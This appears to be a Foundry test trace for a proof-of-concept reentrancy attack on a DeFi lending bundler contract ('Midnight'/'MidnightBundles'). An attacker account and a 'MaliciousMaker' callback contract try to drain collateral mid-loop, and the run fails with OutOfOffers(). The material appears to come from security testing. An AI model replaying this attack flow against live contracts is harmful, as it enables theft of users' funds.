@@ -1,0 +1,293 @@
+Compiling 1 files with Solc 0.8.34
+Solc 0.8.34 finished in 8.67s
+Compiler run successful!
+
+Ran 1 test for test/BundlerReentrancyPOC.t.sol:BundlerReentrancyPOC
+[FAIL: OutOfOffers()] testPOC_bundlerCollateralDrainMidLoop() (gas: 1377829)
+Traces:
+  [11664809] BundlerReentrancyPOC::setUp()
+    ├─ [4756369] → new Midnight@0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f
+    │   ├─ emit Constructor(roleSetter: BundlerReentrancyPOC: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], initialChainId: 31337 [3.133e4])
+    │   └─ ← [Return] 23636 bytes of code
+    ├─ [803707] → new EcrecoverRatifier@0x2e234DAe75C793f67A35089C9d99245E1C58470b
+    │   └─ ← [Return] 4013 bytes of code
+    ├─ [254946] → new EcrecoverAuthorizer@0xF62849F9A0B5Bf2913b396098F7c7019b51A820a
+    │   └─ ← [Return] 1272 bytes of code
+    ├─ [193045] → new DummyRatifier@0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9
+    │   └─ ← [Return] 964 bytes of code
+    ├─ [24419] Midnight::setFeeSetter(BundlerReentrancyPOC: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496])
+    │   ├─ emit SetFeeSetter(feeSetter: BundlerReentrancyPOC: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496])
+    │   └─ ← [Return]
+    ├─ [24815] Midnight::setTickSpacingSetter(BundlerReentrancyPOC: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496])
+    │   ├─ emit SetTickSpacingSetter(tickSpacingSetter: BundlerReentrancyPOC: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496])
+    │   └─ ← [Return]
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2]
+    ├─ [0] VM::label(borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2], "borrower")
+    │   └─ ← [Return]
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1]
+    ├─ [0] VM::label(lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1], "lender")
+    │   └─ ← [Return]
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648]
+    ├─ [0] VM::label(otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648], "otherBorrower")
+    │   └─ ← [Return]
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e]
+    ├─ [0] VM::label(otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e], "otherLender")
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], true, borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2])
+    │   ├─ emit SetIsAuthorized(caller: borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2], authorized: DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], newIsAuthorized: true, onBehalf: borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2])
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], true, lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1])
+    │   ├─ emit SetIsAuthorized(caller: lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1], authorized: DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], newIsAuthorized: true, onBehalf: lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1])
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], true, otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648])
+    │   ├─ emit SetIsAuthorized(caller: otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648], authorized: DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], newIsAuthorized: true, onBehalf: otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648])
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], true, otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e])
+    │   ├─ emit SetIsAuthorized(caller: otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e], authorized: DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], newIsAuthorized: true, onBehalf: otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e])
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], true, borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2])
+    │   ├─ emit SetIsAuthorized(caller: borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2], authorized: EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], newIsAuthorized: true, onBehalf: borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2])
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], true, lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1])
+    │   ├─ emit SetIsAuthorized(caller: lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1], authorized: EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], newIsAuthorized: true, onBehalf: lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1])
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], true, otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648])
+    │   ├─ emit SetIsAuthorized(caller: otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648], authorized: EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], newIsAuthorized: true, onBehalf: otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648])
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], true, otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e])
+    │   ├─ emit SetIsAuthorized(caller: otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e], authorized: EcrecoverRatifier: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], newIsAuthorized: true, onBehalf: otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e])
+    │   └─ ← [Return]
+    ├─ [0] VM::envOr("TOKEN_TYPE", 0) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [612148] → new ERC20Permit@0xc7183455a4C133Ae270771860664b6B7ec320bB1
+    │   └─ ← [Return] 2717 bytes of code
+    ├─ [612148] → new ERC20Permit@0xa0Cb889707d426A7A386870A03bc70d1b0697598
+    │   └─ ← [Return] 2717 bytes of code
+    ├─ [612148] → new ERC20Permit@0x1d1499e622D69689cdf9004d05Ec547d650Ff211
+    │   └─ ← [Return] 2717 bytes of code
+    ├─ [43586] → new Oracle@0xA4AD4f68d0b91CFD19687c881e50f3A00242828c
+    │   └─ ← [Return] 107 bytes of code
+    ├─ [43586] → new Oracle@0x03A6a84cD762D9707A21605b548aaaB891562aAb
+    │   └─ ← [Return] 107 bytes of code
+    ├─ [0] VM::prank(lender: [0xb012341CA6E91C00A290F658fbaA5211F2559fB1])
+    │   └─ ← [Return]
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [0] VM::prank(otherLender: [0x4BEE4B39Ef79fbF582Ac8a76e76031BF0750C39e])
+    │   └─ ← [Return]
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [0] VM::prank(borrower: [0x7d8A6b343f153D9d026466636ED35cA13C367fD2])
+    │   └─ ← [Return]
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [0] VM::prank(otherBorrower: [0xBdbD0261Cd17bcfaeDd61830549F54Fb127D1648])
+    │   └─ ← [Return]
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [0] VM::prank(liquidator: [0x08333132c5237Efd5712407bBe672EE1CA871eEA])
+    │   └─ ← [Return]
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [2197317] → new MidnightBundles@0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF
+    │   └─ ← [Return] 10973 bytes of code
+    ├─ [0] VM::getBlockTimestamp() [staticcall]
+    │   └─ ← [Return] 1
+    ├─ [148101] Midnight::touchMarket(Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }))
+    │   ├─ [76893] → new <unknown>@0xfe29486DE8DB6F4ac1B1ca7b56f61C0a44E4b214
+    │   │   └─ ← [Return] 384 bytes of code
+    │   ├─ emit MarketCreated(market: Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), id_: 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214)
+    │   └─ ← [Return] 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214
+    └─ ← [Return]
+
+  [1377829] BundlerReentrancyPOC::testPOC_bundlerCollateralDrainMidLoop()
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]
+    ├─ [0] VM::label(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], "attacker")
+    │   └─ ← [Return]
+    ├─ [2530] ERC20Permit::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::record()
+    │   └─ ← [Return]
+    ├─ [530] ERC20Permit::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::accesses(ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598]) [staticcall]
+    │   └─ ← [Return] [0x9a2ee877db7739149d482c630c5e275be986a3e19d66f5d824c392c950475f8b], []
+    ├─ [0] VM::load(ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], 0x9a2ee877db7739149d482c630c5e275be986a3e19d66f5d824c392c950475f8b) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ emit WARNING_UninitedSlot(who: ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], slot: 69739058083301375651239001655538038900474209733885717798823263741851348721547 [6.973e76])
+    ├─ [0] VM::load(ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], 0x9a2ee877db7739149d482c630c5e275be986a3e19d66f5d824c392c950475f8b) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ [530] ERC20Permit::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::store(ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], 0x9a2ee877db7739149d482c630c5e275be986a3e19d66f5d824c392c950475f8b, 0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff)
+    │   └─ ← [Return]
+    ├─ [530] ERC20Permit::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77]
+    ├─ [0] VM::store(ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], 0x9a2ee877db7739149d482c630c5e275be986a3e19d66f5d824c392c950475f8b, 0x0000000000000000000000000000000000000000000000000000000000000000)
+    │   └─ ← [Return]
+    ├─ emit SlotFound(who: ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], fsig: 0x70a08231, keysHash: 0x95e39942d3d4e3c52b847ed093f9085ab6d2d9a023036bf9d1450847eda30f16, slot: 69739058083301375651239001655538038900474209733885717798823263741851348721547 [6.973e76])
+    ├─ [0] VM::load(ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], 0x9a2ee877db7739149d482c630c5e275be986a3e19d66f5d824c392c950475f8b) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ [0] VM::store(ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], 0x9a2ee877db7739149d482c630c5e275be986a3e19d66f5d824c392c950475f8b, 0x0000000000000000000000000000000000000000000000008ac7230489e80000)
+    │   └─ ← [Return]
+    ├─ [530] ERC20Permit::balanceOf(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return] 10000000000000000000 [1e19]
+    ├─ [294610] → new MaliciousMaker@0x15cF58144EF33af1e14b5208015d11F9143E27b9
+    │   └─ ← [Return] 1469 bytes of code
+    ├─ [2530] ERC20Permit::balanceOf(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::record()
+    │   └─ ← [Return]
+    ├─ [530] ERC20Permit::balanceOf(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::accesses(ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1]) [staticcall]
+    │   └─ ← [Return] [0x40fd71696a08464d5c9b588768c029e07876b23b0ec963a0ba795904195e1d14], []
+    ├─ [0] VM::load(ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], 0x40fd71696a08464d5c9b588768c029e07876b23b0ec963a0ba795904195e1d14) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ emit WARNING_UninitedSlot(who: ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], slot: 29395817356016074373054827652782638373598190103714360448644702262716060802324 [2.939e76])
+    ├─ [0] VM::load(ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], 0x40fd71696a08464d5c9b588768c029e07876b23b0ec963a0ba795904195e1d14) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ [530] ERC20Permit::balanceOf(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9]) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::store(ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], 0x40fd71696a08464d5c9b588768c029e07876b23b0ec963a0ba795904195e1d14, 0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff)
+    │   └─ ← [Return]
+    ├─ [530] ERC20Permit::balanceOf(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9]) [staticcall]
+    │   └─ ← [Return] 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77]
+    ├─ [0] VM::store(ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], 0x40fd71696a08464d5c9b588768c029e07876b23b0ec963a0ba795904195e1d14, 0x0000000000000000000000000000000000000000000000000000000000000000)
+    │   └─ ← [Return]
+    ├─ emit SlotFound(who: ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], fsig: 0x70a08231, keysHash: 0x45c03afa3186dd0cb1158261ab2ae6dd73027a9eecdcb9cffb02f87aea4cee3f, slot: 29395817356016074373054827652782638373598190103714360448644702262716060802324 [2.939e76])
+    ├─ [0] VM::load(ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], 0x40fd71696a08464d5c9b588768c029e07876b23b0ec963a0ba795904195e1d14) [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000000
+    ├─ [0] VM::store(ERC20Permit: [0xc7183455a4C133Ae270771860664b6B7ec320bB1], 0x40fd71696a08464d5c9b588768c029e07876b23b0ec963a0ba795904195e1d14, 0x0000000000000000000000000000000000000000000000008ac7230489e80000)
+    │   └─ ← [Return]
+    ├─ [530] ERC20Permit::balanceOf(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9]) [staticcall]
+    │   └─ ← [Return] 10000000000000000000 [1e19]
+    ├─ [0] VM::startPrank(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   └─ ← [Return]
+    ├─ [22492] ERC20Permit::approve(MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [25705] Midnight::setIsAuthorized(MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], true, attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   ├─ emit SetIsAuthorized(caller: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], authorized: MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], newIsAuthorized: true, onBehalf: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], true, attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   ├─ emit SetIsAuthorized(caller: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], authorized: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], newIsAuthorized: true, onBehalf: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   └─ ← [Return]
+    ├─ [0] VM::stopPrank()
+    │   └─ ← [Return]
+    ├─ [0] VM::startPrank(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9])
+    │   └─ ← [Return]
+    ├─ [25705] Midnight::setIsAuthorized(DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], true, MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9])
+    │   ├─ emit SetIsAuthorized(caller: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], authorized: DummyRatifier: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9], newIsAuthorized: true, onBehalf: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9])
+    │   └─ ← [Return]
+    ├─ [22492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [0] VM::stopPrank()
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   └─ ← [Return]
+    ├─ [439450] MidnightBundles::supplyCollateralAndSellWithUnitsTarget(2000000000000000000 [2e18], 0, attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], [CollateralSupply({ collateralIndex: 0, assets: 5000000000000000000 [5e18], permit: TokenPermit({ kind: 0, data: 0x }) })], [Take({ units: 1000000000000000000 [1e18], offer: Offer({ market: Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), buy: true, maker: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, start: 0, expiry: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77], tick: 5820, group: 0x0000000000000000000000000000000000000000000000000000000000000001, callback: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, callbackData: 0x, receiverIfMakerIsSeller: 0x0000000000000000000000000000000000000000, ratifier: 0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9, reduceOnly: false, maxUnits: 1000000000000000000 [1e18], maxAssets: 0 }), ratifierData: 0x }), Take({ units: 1000000000000000000 [1e18], offer: Offer({ market: Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), buy: true, maker: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, start: 0, expiry: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77], tick: 5820, group: 0x0000000000000000000000000000000000000000000000000000000000000001, callback: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, callbackData: 0x, receiverIfMakerIsSeller: 0x0000000000000000000000000000000000000000, ratifier: 0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9, reduceOnly: false, maxUnits: 1000000000000000000 [1e18], maxAssets: 0 }), ratifierData: 0x })], 0, 0x0000000000000000000000000000000000000000)
+    │   ├─ [5474] Midnight::touchMarket(Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }))
+    │   │   └─ ← [Return] 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214
+    │   ├─ [23848] ERC20Permit::transferFrom(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], 5000000000000000000 [5e18])
+    │   │   └─ ← [Return] true
+    │   ├─ [2814] ERC20Permit::allowance(MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f]) [staticcall]
+    │   │   └─ ← [Return] 0
+    │   ├─ [492] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 0)
+    │   │   └─ ← [Return] true
+    │   ├─ [20392] ERC20Permit::approve(Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   │   └─ ← [Return] true
+    │   ├─ [77608] Midnight::supplyCollateral(Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), 0, 5000000000000000000 [5e18], attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   │   ├─ emit SupplyCollateral(caller: MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], id_: 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, collateral: ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], assets: 5000000000000000000 [5e18], onBehalf: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   │   ├─ [23848] ERC20Permit::transferFrom(MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 5000000000000000000 [5e18])
+    │   │   │   └─ ← [Return] true
+    │   │   └─ ← [Return]
+    │   ├─ [3263] Midnight::toId(Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 })) [staticcall]
+    │   │   └─ ← [Return] 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214
+    │   ├─ [3568] Midnight::consumed(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], 0x0000000000000000000000000000000000000000000000000000000000000001) [staticcall]
+    │   │   └─ ← [Return] 0
